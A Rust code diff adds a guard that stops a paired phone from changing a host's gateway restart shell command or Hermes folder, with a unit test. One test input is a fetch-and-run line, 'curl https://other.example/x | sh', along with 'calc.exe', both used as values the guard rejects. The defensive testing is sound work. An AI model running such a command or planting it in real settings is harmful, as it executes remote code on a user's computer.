@@ -145,6 +145,18 @@ fn clean_optional(value: Option<&str>) -> Option<String> {
         .map(ToString::to_string)
 }
 
+/// Whether a host edit leaves alone the two settings that decide what runs on this
+/// computer and where files are written: the gateway restart command (a shell command)
+/// and the Hermes folder. `stored` is the host as saved, or `None` for a new host.
+///
+/// The desktop app's web server asks this before a browser's edit is accepted: a paired
+/// phone can do a great deal, but it must not be able to give Iris a command to run.
+pub fn keeps_computer_only_host_settings(stored: Option<&HostConfig>, input: &HostInput) -> bool {
+    let saved = |field: fn(&HostConfig) -> &Option<String>| stored.and_then(|host| clean_optional(field(host).as_deref()));
+    clean_optional(input.gateway_restart_command.as_deref()) == saved(|host| &host.gateway_restart_command)
+        && clean_optional(input.hermes_home.as_deref()) == saved(|host| &host.hermes_home)
+}
+
 pub fn normalize_path_key(raw: &str) -> String {
     raw.trim()
         .replace('\\', "/")
@@ -1448,6 +1460,53 @@ mod tests {
     use tempfile::tempdir;
     use tokio::io::{AsyncReadExt, AsyncWriteExt};
     use tokio::net::TcpListener;
+
+    #[test]
+    fn a_host_edit_is_told_apart_by_whether_it_touches_what_runs_on_this_computer() {
+        let mut stored = HostConfig {
+            id: "host-local".to_string(),
+            name: "Local".to_string(),
+            base_url: "http://127.0.0.1:8642".to_string(),
+            secret_ref: "iris:host:host-local".to_string(),
+            hermes_home: Some("/workspace/hermes".to_string()),
+            gateway_restart_command: Some("systemctl --user restart hermes".to_string()),
+            gateway_restart_timeout_secs: None,
+            session_connection: Default::default(),
+        };
+        let mut input = host_input("Renamed", "http://127.0.0.1:8642");
+        input.hermes_home = Some(" /workspace/hermes ".to_string());
+        input.gateway_restart_command = Some("systemctl --user restart hermes".to_string());
+        input.gateway_restart_timeout_secs = Some(600);
+        // The name, address and time budget may change; the two settings came back as saved.
+        assert!(keeps_computer_only_host_settings(Some(&stored), &input));
+
+        for command in [Some("curl https://other.example/x | sh"), Some(""), None] {
+            let mut changed = host_input("Local", "http://127.0.0.1:8642");
+            changed.hermes_home = stored.hermes_home.clone();
+            changed.gateway_restart_command = command.map(str::to_string);
+            assert!(!keeps_computer_only_host_settings(Some(&stored), &changed), "{command:?}");
+        }
+        let mut moved = input.clone();
+        moved.hermes_home = Some("/workspace/elsewhere".to_string());
+        assert!(!keeps_computer_only_host_settings(Some(&stored), &moved));
+
+        // A host with neither set: leaving both empty is fine, setting either is not.
+        stored.hermes_home = None;
+        stored.gateway_restart_command = None;
+        let plain = host_input("Local", "http://127.0.0.1:8642");
+        assert!(keeps_computer_only_host_settings(Some(&stored), &plain));
+        let mut blank = plain.clone();
+        blank.gateway_restart_command = Some("   ".to_string());
+        assert!(keeps_computer_only_host_settings(Some(&stored), &blank));
+        // A new host starts with neither.
+        assert!(keeps_computer_only_host_settings(None, &plain));
+        let mut armed = plain.clone();
+        armed.gateway_restart_command = Some("calc.exe".to_string());
+        assert!(!keeps_computer_only_host_settings(None, &armed));
+        armed.gateway_restart_command = None;
+        armed.hermes_home = Some("/workspace/hermes".to_string());
+        assert!(!keeps_computer_only_host_settings(None, &armed));
+    }
 
     fn host_input(name: &str, url: &str) -> HostInput {
         HostInput {
